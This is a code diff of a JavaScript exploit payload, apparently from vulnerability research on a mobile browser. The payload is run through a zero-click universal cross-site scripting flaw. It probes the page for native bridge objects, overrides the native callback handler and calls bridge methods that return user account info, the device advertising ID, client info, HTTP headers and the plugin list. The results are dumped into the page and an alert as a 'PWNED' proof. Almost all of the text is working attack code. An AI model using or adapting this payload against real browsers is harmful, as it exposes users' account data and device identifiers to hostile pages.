@@ -27,61 +27,53 @@ body{font-family:sans-serif;text-align:center;padding-top:60px;background:#f5f5f
 var RACE_URL = new URL('./race_feeds.html', location.href).href;
 var LATE_ROUNDS = [9000, 12000, 15000, 18000]; /* 晚场保险轮询时刻(ms) */
 
-/* 与race_feeds.html的payload保持一致（改需同步） */
+/* 与race_feeds.html的payload保持一致（改需同步）——桥深探v2 */
 function WIN_PAYLOAD() {
-  if (window.__ENUM_DONE) { return; }
-  window.__ENUM_DONE = 1;
-  var STD = ["postMessage","blur","focus","close","parent","opener","top","length","frames","closed","location","self","window","document","name","customElements","history","navigation","locationbar","menubar","personalbar","scrollbars","statusbar","toolbar","status","frameElement","navigator","origin","external","screen","innerWidth","innerHeight","scrollX","pageXOffset","scrollY","pageYOffset","visualViewport","screenX","screenY","outerWidth","outerHeight","devicePixelRatio","clientInformation","screenLeft","screenTop","defaultStatus","defaultstatus","styleMedia","trustedTypes","isSecureContext","performance","stop","open","alert","confirm","prompt","print","queueMicrotask","requestAnimationFrame","cancelAnimationFrame","captureEvents","releaseEvents","requestIdleCallback","cancelIdleCallback","getComputedStyle","matchMedia","moveTo","moveBy","resizeTo","resizeBy","scroll","scrollTo","scrollBy","getSelection","find","webkitRequestAnimationFrame","webkitCancelAnimationFrame","fetch","btoa","atob","setTimeout","clearTimeout","setInterval","clearInterval","createImageBitmap","crypto","indexedDB","webkitStorageInfo","sessionStorage","localStorage","scheduler","chrome","caches","cookieStore","launchQueue","sharedStorage","documentPictureInPicture","speechSynthesis","webpackChunk","Turbo","litHtmlVersions","event","crossOriginIsolated","reportError","structuredClone","getScreenDetails","queryLocalFonts","showDirectoryPicker","showOpenFilePicker","showSaveFilePicker","originAgentCluster","credentialless","fence","webkitRequestFileSystem","webkitResolveLocalFileSystemURL","orientation","openDatabase","attr_list","attr","obj","TEMPORARY","PERSISTENT","__ENUM_DONE"];
-  function isOn(k) {
-    return k.length > 2 && k.slice(0, 2) === 'on' && /^[a-z]+$/.test(k.slice(2));
-  }
-  function keep(k) {
-    return STD.indexOf(k) === -1 && !isOn(k);
-  }
-  var found = [];
-  try {
-    for (var k in window) { if (keep(k)) { found.push(k); } }
-  } catch (e) { }
-
-  var out = '<h3>ENUM@' + location.host + ' — ' + found.length +
-    ' js objects (for-in)</h3><pre>' + found.join(', ') + '</pre><hr>';
-  for (var i = 0; i < found.length; i++) {
-    var name = found[i];
-    out += '<b>' + name + '</b>';
+  if (window.__PROBE2_DONE) { return; }
+  window.__PROBE2_DONE = 1;
+  var R = { proof: 'PROBE2@' + location.href };
+  var out = '';
+  var KEYS = ['_hwbrNative', 'arkWeb', 'hwbrowser', 'INTERFACE_HOST',
+    'XL_Transcode_API', '_XL_Transcode_API_Bridge_',
+    'detectSimulatedClickRiskEnhanced', 'baizeWdk', 'pageMeta', 'registerSW'];
+  for (var i = 0; i < KEYS.length; i++) {
     try {
-      var v = window[name];
-      out += ' (' + typeof v + '):<br>';
-      if (v && (typeof v === 'object' || typeof v === 'function')) {
-        var ms = [];
-        for (var m in v) {
-          try { ms.push('----' + typeof v[m] + ': ' + m); }
-          catch (e2) { ms.push('----ERR: ' + m); }
-        }
-        out += ms.join('<br>') + '<br>';
+      var v = window[KEYS[i]];
+      out += KEYS[i] + ' => ' + typeof v;
+      if (v !== null && v !== undefined) {
+        try {
+          var names = Object.getOwnPropertyNames(v);
+          out += ' [' + names.slice(0, 30).join(',') +
+            (names.length > 30 ? ' +' + (names.length - 30) + 'more' : '') + ']';
+        } catch (e2) { }
       }
-    } catch (e) { out += ' (access error)<br>'; }
+      out += '\n';
+    } catch (e) { out += KEYS[i] + ' => ERR\n'; }
   }
-  out += '<hr><h3>ownProps差集（含不可枚举，for-in会漏）</h3>';
-  var diff = [];
-  try {
-    diff = Object.getOwnPropertyNames(window).filter(function (n) { return keep(n); });
-    out += '<pre>' + diff.join(', ') + '</pre>';
-  } catch (e) { out += '(ERR ' + e + ')'; }
-  out += '<hr><h3>已知桥探测</h3><pre>';
-  var KNOWN = ['_hwbrNative', 'hwbr', 'systemSharingJSInterface', 'jsBridge', 'HarmonyJSBridge'];
-  for (var j = 0; j < KNOWN.length; j++) {
-    try { out += KNOWN[j] + ' => ' + typeof window[KNOWN[j]] + '\n'; }
-    catch (e3) { out += KNOWN[j] + ' => ERR\n'; }
+  window.hwbr = window.hwbr || {};
+  window.hwbr.callbackFromNative = function (id, ok, code, content, keep) {
+    try {
+      var s = (typeof content === 'string') ? content : JSON.stringify(content);
+      if (s && s.length > 500) { s = s.substring(0, 500) + '...(' + s.length + ' chars)'; }
+      R[id] = 'ok=' + ok + ' code=' + code + ' ' + s;
+    } catch (e) { R[id] = String(content); }
+  };
+  function call(id, svc, act, args) {
+    try { window._hwbrNative.invoke(svc, act, id, JSON.stringify(args), -1); }
+    catch (e) { R[id] = 'ERR ' + e; }
   }
-  out += '</pre>';
-
-  document.title = 'ENUM-PWNED@' + location.host;
-  try { document.write(out); } catch (e) { }
-  try {
-    alert('[H-016 ENUM] 零click UXSS命中: ' + location.host +
-      '\nfor-in: ' + found.length + ' objects\n' + found.join(', ').substring(0, 600) +
-      '\nownProps差集: ' + diff.length + '\n' + diff.join(', ').substring(0, 400));
-  } catch (e) { }
+  call('pl', 'app', 'getPluginList', []);
+  call('ci', 'browser', 'getClientInfo', []);
+  call('ph', 'browser', 'getPublicHttpHeader', []);
+  call('ui', 'account', 'getUserInfo', []);
+  call('oa', 'device', 'getOaid', []);
+  call('st', 'app', 'getAppStatus', []);
+  setTimeout(function () {
+    var dump = out + '\n=== invoke ===\n' + JSON.stringify(R, null, 1);
+    document.title = 'PROBE2-PWNED@' + location.host;
+    try { document.write('<pre>' + dump.replace(/&/g, '&amp;').replace(/</g, '&lt;') + '</pre>'); } catch (e) { }
+    try { alert('[H-016 PROBE2] ' + location.host + '\n' + dump.substring(0, 1600)); } catch (e) { }
+  }, 2500);
 }
 
 function RETRY_PAYLOAD() {
